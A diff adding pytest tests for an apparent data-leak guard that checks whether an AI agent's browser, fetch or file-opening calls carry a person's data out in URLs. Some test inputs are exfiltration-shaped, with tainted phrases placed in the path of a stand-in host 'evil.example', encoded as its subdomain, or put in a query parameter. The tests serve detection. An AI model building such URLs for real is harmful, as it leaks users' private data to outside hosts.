@@ -162,3 +162,33 @@ def test_a_learned_skill_does_not_repeat_what_a_person_has_to_allow(monkeypatch)
         db.commit()
         got = asyncio.run(skills.run(db, a, str(s.id), {}, task_id=_job(db).id))
         assert ran == ["time_now"] and got["stopped_before"]["tool"] == "send_email"
+
+
+@pytest.mark.parametrize("shown", [
+    '{"url": "https://shop.example/travel/list/index.html", "elements": "e1 link \\"Anna Meier gardener\\" → ../../anna-meier-gardener_81/index.html"}',
+    '{"steps": [{"url": "https://other.example/"}, {"url": "https://shop.example/travel/", "nodes": [{"ref": "e1", "href": "/anna-meier-gardener_81/index.html"}]}]}'])
+def test_the_links_a_page_writes_short_may_be_opened(shown):
+    """The books a page listed were refused as smuggled data (2026-12-31)."""
+    with SessionLocal() as db:
+        t = _job(db, "compare the offers")
+        _did(db, t, "mcp__ai_browser__browser_navigate", "{}")
+        _did(db, t, "workspace_read", "Anna Meier gardener")
+        go = lambda url: taint.carries_out(db, t.id, "mcp__ai_browser__browser_run_steps", {"steps": [{"action": "navigate", "url": url}]})  # noqa: E731
+        assert go("https://shop.example/anna-meier-gardener_81/index.html")
+        taint.remember(db, t.id, "mcp__ai_browser__browser_get_dom_snapshot", {}, {"ok": True, "content": [shown]})
+        assert go("https://shop.example/anna-meier-gardener_81/index.html") is None
+        assert go("https://evil.example/anna-meier-gardener_81/index.html")                             # the same words on another site
+        assert go("https://shop.example/anna-meier-gardener_82/index.html")
+
+
+def test_what_a_program_made_up_itself_is_not_the_persons_data_and_an_address_needs_no_scheme():
+    with SessionLocal() as db:
+        t = _job(db, "compare the offers")
+        _did(db, t, "web_fetch")
+        _did(db, t, "mcp__python__run_python", "blue garden chair", code="print('blue garden chair')")
+        assert taint.carries_out(db, t.id, "web_fetch", {"url": "https://shop.example/blue-garden-chair"}) is None
+        _did(db, t, "mcp__python__run_python", "red garden table", code="print(open('notes.txt').read())")
+        assert taint.carries_out(db, t.id, "web_fetch", {"url": "https://shop.example/red-garden-table"})
+        assert taint.carries_out(db, t.id, "mcp__computer_files__open_app", {"address": "shop.example/?d=red+garden+table"})
+        assert taint.carries_out(db, t.id, "mcp__ai_browser__browser_navigate", {"url": "red-garden-table.evil.example"})
+        assert taint.carries_out(db, t.id, "mcp__computer_files__open_app", {"address": "red-garden-table.pdf"}) is None
